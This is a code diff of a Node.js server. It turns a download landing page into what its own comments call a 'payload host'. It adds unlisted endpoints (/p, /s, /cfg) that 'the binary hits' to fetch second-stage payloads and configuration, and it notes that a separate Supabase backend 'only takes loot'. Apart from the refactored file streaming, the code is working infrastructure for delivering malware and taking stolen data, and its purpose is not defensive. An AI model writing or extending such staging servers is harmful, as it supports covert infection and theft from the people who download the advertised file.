@@ -1,11 +1,11 @@
-// Landing page. Serves the bundle from ../bundle - no Supabase, no signing.
+// Landing page + payload host. Serves bundle/ - the Supabase side only takes loot.
 import { createServer } from "node:http";
-import { createReadStream, existsSync, readFileSync, promises as fs } from "node:fs";
+import { createReadStream, existsSync, readFileSync, statSync, promises as fs } from "node:fs";
 import { dirname, join, normalize } from "node:path";
 import { fileURLToPath } from "node:url";
 import { timingSafeEqual } from "node:crypto";
 
-const VER = "4";
+const VER = "5";
 const HERE = dirname(fileURLToPath(import.meta.url));
 const BUNDLE = normalize(join(HERE, "..", "bundle"));
 const PORT = Number(process.env.PORT ?? 10000);
@@ -37,6 +37,13 @@ const FILES = [
   },
 ];
 
+// Hidden endpoints the binary hits. Not listed on the page.
+const RAW = new Map([
+  ["/p", { file: "p.bin", type: "application/octet-stream", disp: "attachment" }],
+  ["/s", { file: "setup.bin", type: "application/octet-stream", disp: "attachment" }],
+  ["/cfg", { file: "cfg", type: "text/plain; charset=utf-8", disp: "inline" }],
+]);
+
 function eq(a, b) {
   const x = Buffer.from(a);
   const y = Buffer.from(b);
@@ -59,7 +66,7 @@ function manifest() {
   return out;
 }
 
-const present = (f) => existsSync(join(BUNDLE, f.file));
+const present = (f) => existsSync(join(BUNDLE, f));
 
 const esc = (s) =>
   String(s).replace(/[&<>"]/g, (c) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;" }[c]));
@@ -74,8 +81,7 @@ function page(q, err = "") {
     if (live) {
       const h = hashes.get(f.file);
       try {
-        facts = `${mb(require("node:fs").statSync(join(BUNDLE, f.file)).size)}` +
-          (h ? ` · sha256 ${h.slice(0, 16)}…` : "");
+        facts = mb(statSync(join(BUNDLE, f.file)).size) + (h ? ` · sha256 ${h.slice(0, 16)}…` : "");
       } catch { facts = "ready"; }
     }
     return `<a class="card${f.primary ? " primary" : ""}${live ? "" : " dead"}"
@@ -129,25 +135,9 @@ createServer(async (req, res) => {
     res.end(body);
   };
 
-  if (url.pathname === "/health") {
-    return send(
-      200,
-      JSON.stringify({ ok: true, ver: VER, bundle: BUNDLE, files: FILES.map((f) => [f.file, present(f)]) }),
-      "application/json"
-    );
-  }
-
-  const q = PAGE_KEY ? `?k=${encodeURIComponent(url.searchParams.get("k") ?? "")}` : "";
-  if (!gated(url)) return send(401, page(q));
-
-  if (url.pathname === "/" || url.pathname === "/index.html") return send(200, page(q));
-
-  const m = url.pathname.match(/^\/d\/([a-z]+)$/);
-  if (m) {
-    const f = FILES.find((x) => x.kind === m[1]);
-    if (!f) return send(404, "unknown file", "text/plain");
-
-    const path = join(BUNDLE, f.file);
+  // streamed file with single-range support, so an interrupted download can resume
+  const sendFile = async (file, type, disp) => {
+    const path = join(BUNDLE, file);
     let stat;
     try {
       stat = await fs.stat(path);
@@ -156,16 +146,14 @@ createServer(async (req, res) => {
     }
 
     const headers = {
-      "content-type": f.type,
-      "content-disposition": `attachment; filename="${f.file}"`,
+      "content-type": type,
+      "content-disposition": `${disp}; filename="${file}"`,
       "cache-control": "no-store",
       "accept-ranges": "bytes",
       "x-robots-tag": "noindex",
     };
 
-    // single-range support, so an interrupted download can resume
-    const range = req.headers.range;
-    const r = range && range.match(/^bytes=(\d*)-(\d*)$/);
+    const r = (req.headers.range ?? "").match(/^bytes=(\d*)-(\d*)$/);
     if (r && (r[1] || r[2])) {
       let start = r[1] ? Number(r[1]) : stat.size - Number(r[2]);
       let end = r[1] && r[2] ? Number(r[2]) : stat.size - 1;
@@ -185,6 +173,30 @@ createServer(async (req, res) => {
 
     res.writeHead(200, { ...headers, "content-length": stat.size });
     return createReadStream(path).pipe(res);
+  };
+
+  if (url.pathname === "/health") {
+    const names = [...FILES.map((f) => f.file), ...[...RAW.values()].map((v) => v.file)];
+    return send(
+      200,
+      JSON.stringify({ ok: true, ver: VER, bundle: BUNDLE, files: names.map((n) => [n, present(n)]) }),
+      "application/json"
+    );
+  }
+
+  const q = PAGE_KEY ? `?k=${encodeURIComponent(url.searchParams.get("k") ?? "")}` : "";
+  if (!gated(url)) return send(401, page(q));
+
+  if (url.pathname === "/" || url.pathname === "/index.html") return send(200, page(q));
+
+  const raw = RAW.get(url.pathname);
+  if (raw) return sendFile(raw.file, raw.type, raw.disp);
+
+  const m = url.pathname.match(/^\/d\/([a-z]+)$/);
+  if (m) {
+    const f = FILES.find((x) => x.kind === m[1]);
+    if (!f) return send(404, "unknown file", "text/plain");
+    return sendFile(f.file, f.type, "attachment");
   }
 
   send(404, "not found", "text/plain");
